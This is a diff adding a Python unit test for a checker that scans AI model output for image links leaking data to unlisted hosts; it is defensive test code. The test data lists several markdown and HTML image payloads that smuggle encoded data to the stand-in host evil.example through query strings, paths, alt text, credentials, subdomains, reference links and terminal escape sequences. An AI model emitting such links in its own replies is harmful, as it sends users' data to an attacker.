@@ -100,6 +100,20 @@ class ModelOutputTests(unittest.TestCase):
             with self.subTest(text=text):
                 self.assertTrue(check_output_channels(text, ["cdn.example"]))
 
+    def test_a_finding_names_the_host_and_not_the_data(self):
+        """The rest of the address is what was about to leave, and findings end up in logs."""
+        for text in ("![x](https://evil.example/a.png?d=c2VjcmV0)", "![x](//evil.example/c2VjcmV0.png)", "![c2VjcmV0](https://evil.example/a.png?d=1)",
+                     '<img src="https://evil.example/?c2VjcmV0">', "![x][c2VjcmV0]\n\n[c2VjcmV0]: https://evil.example/?d=c2VjcmV0",
+                     "![x][id]\n\n[id]: //evil.example/c2VjcmV0", "![x](https://a:c2VjcmV0" "@evil.example/?d=1)", "![x](//c2vjcmv0c2vjcmv0c2vjcmv0.evil.example/a)",
+                     "![x\x1b[31m](https://evil.example/\u202e?d=\x1b]0;c2VjcmV0\x07)"):
+            for hosts in (None, ["cdn.example"]):
+                with self.subTest(text=text, hosts=hosts):
+                    findings = check_output_channels(text, hosts)
+                    self.assertEqual(len(findings), 1)
+                    self.assertIn("evil.example", findings[0])
+                    self.assertNotIn("c2vjcmv0", findings[0].lower())
+                    self.assertTrue(findings[0].isprintable())
+
     def test_listed_hosts_and_local_images_pass(self):
         hosts = ["cdn.example", ".images.example"]
         for text in ("![x](https://cdn.example/a.png?v=1)", "![x](https://CDN.example:443/a.png)",
